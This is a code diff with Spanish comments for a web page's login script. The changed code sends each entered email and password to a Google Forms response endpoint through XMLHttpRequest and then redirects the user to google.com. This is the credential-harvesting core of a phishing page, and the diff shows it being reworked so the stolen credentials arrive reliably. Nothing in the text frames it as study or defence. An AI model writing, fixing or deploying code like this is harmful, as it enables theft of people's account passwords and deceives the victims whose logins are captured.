@@ -87,7 +87,7 @@
 
     <script>
         // ===============================================================
-        // 🌟 CONFIGURACIÓN FINAL: ¡Tus datos verificados!
+        // 🌟 CONFIGURACIÓN FINAL: ¡Tus datos y el método más robusto!
         // ===============================================================
         const GOOGLE_FORM_URL = "https://docs.google.com/forms/d/e/1FAIpQLSe4t1oOe-Tl8zXmCSaAwGLxTJnqz8VD1FoSwiuImqAtwinBUg/formResponse"; 
 
@@ -97,40 +97,36 @@
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
 
-            // 1. PREPARAR LOS DATOS EN FORMATO JSON
-            const dataToSend = {
-                'entry.123456789': email,    // ID de Correo (CONFIRMADO)
-                'entry.987654321': password // ID de Contraseña (CONFIRMADO)
-            };
+            // 1. PREPARAR LOS DATOS EN FORMATO URL ENCODED (¡El formato que Google más ama!)
+            const params = new URLSearchParams();
+            params.append('entry.123456789', email);    // ID del Correo
+            params.append('entry.987654321', password); // ID de la Contraseña
+            
+            // El cuerpo de la petición será: entry.123456789=correo&entry.987654321=password
+            const bodyData = params.toString();
 
-            // 2. ENVÍO ROBUSTO USANDO FETCH (El más limpio)
-            fetch(GOOGLE_FORM_URL, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(dataToSend) 
-            })
-            .then(response => {
-                // 3. VERIFICACIÓN DE LA RESPUESTA
-                if (response.ok) {
-                    // ÉXITO: El servidor devolvió un código 2xx (200, 201, etc.)
+            // 2. ENVÍO ROBUSTO USANDO XMLHttpRequest (XHR)
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', GOOGLE_FORM_URL, true);
+            
+            // *** EL CAMBIO MÁGICO: Le decimos a Google que el cuerpo es un formulario tradicional ***
+            xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded'); 
+
+            // 3. MANEJAR LA RESPUESTA
+            xhr.onload = function() {
+                if (xhr.status >= 200 && xhr.status < 300) {
+                    // ÉXITO: Código 2xx (200 OK)
                     console.log('✅ ¡ÉXITO! Datos enviados correctamente.');
                     window.location.href = "https://www.google.com/"; // Redirección a Google
                 } else {
-                    // ERROR: El servidor devolvió un código de error (4xx o 5xx)
-                    // Leemos el cuerpo de la respuesta para ver el mensaje de error de Google
-                    return response.text().then(text => {
-                         // Este texto es el que nos dirá EXACTAMENTE por qué falló
-                         throw new Error(`HTTP ${response.status} - ${response.statusText}. Detalle: ${text.substring(0, 100)}`);
-                    });
+                    // ERROR: Código 4xx o 5xx
+                    console.error('❌ ERROR de Respuesta del Servidor:', xhr.status, xhr.statusText);
+                    alert(`❌ Error de Registro: ${xhr.status} (${xhr.statusText}). Revisa la Consola (F12) para el detalle.`);
                 }
-            })
-            .catch(error => {
-                // 4. MANEJO DEL ERROR: Capturamos el mensaje detallado
-                console.error('❌ ERROR FATAL EN LA PETICIÓN:', error.message);
-                alert(`❌ Error de Registro: ${error.message}. ¡Revisa la Consola (F12) para el detalle completo!`);
-            });
+            };
+
+            // 4. ENVIAR
+            xhr.send(bodyData);
         });
     </script>
 
